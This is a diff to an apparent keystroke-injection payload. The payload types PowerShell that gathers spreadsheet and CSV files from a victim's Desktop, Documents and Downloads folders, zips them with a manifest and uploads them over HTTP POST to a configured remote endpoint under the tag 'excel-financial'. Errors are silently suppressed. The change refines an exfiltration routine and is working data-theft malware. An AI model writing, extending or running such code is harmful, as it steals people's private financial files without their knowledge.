@@ -15,9 +15,15 @@ STRING  application/octet-stream`r`n`r`n";$t="`r`n--$b--`r`n";$w=New-Object
 STRING  Net.WebClient;$w.Headers.Add('Content-Type',"multipart/form-data;
 STRING  boundary=$b");try{$w.UploadData($sg.w,'POST',$e.GetBytes($h)+$y+$e.GetBytes($t))|Out-Null}catc
 STRING h{}}else{try{(New-Object
-STRING  Net.WebClient).UploadFile($sg.u,'POST',$f)|Out-Null}catch{}}};$z=$env:TEMP+'\x.zip';Get-ChildI
-STRING tem
-STRING  $env:USERPROFILE -Recurse -Depth 4 -Force -Include *.xls*,*.csv -EA 0|Where {$_.Length -lt
-STRING  10MB -and $_.Name -notlike '~$*'}|Select -First 300|Compress-Archive -Dest $z
-STRING  -Force;if(Test-Path $z){UD $z 'excel-financial'}"
+STRING  Net.WebClient).UploadFile($sg.u,'POST',$f)|Out-Null}catch{}}};$o=$env:TEMP+'\xf';if(Test-Path
+STRING  $o){rm $o -Recurse -Force};mkdir $o|Out-Null;$m=@();foreach($d in
+STRING  'Desktop','Documents','Downloads'){$b=Join-Path $env:USERPROFILE $d;if(!(Test-Path
+STRING  $b)){continue};Get-ChildItem $b -Force -File -EA 0|Where Name -match '\.(xlsx|xls|csv)$'|Where
+STRING  {$_.Length -lt 10MB -and $_.Name -notlike '~$*'}|Select-Object -First
+STRING  60|ForEach-Object{$m+=$_.FullName;Copy-Item $_.FullName
+STRING  ($o+'\'+$_.Name+'_'+[guid]::NewGuid().ToString().Substring(0,4)) -Force -EA 0}};if($m.Count
+STRING  -gt 0){$m|Out-File ($o+'\manifest.txt') -Encoding utf8;Compress-Archive -Path ($o+'\*')
+STRING  -DestinationPath ($env:TEMP+'\xf.zip') -Force;UD ($env:TEMP+'\xf.zip')
+STRING  'excel-financial'}else{'Tiada spreadsheet'|Out-File ($o+'\_none.txt');UD ($o+'\_none.txt')
+STRING  'excel-financial-none'}"
 ENTER
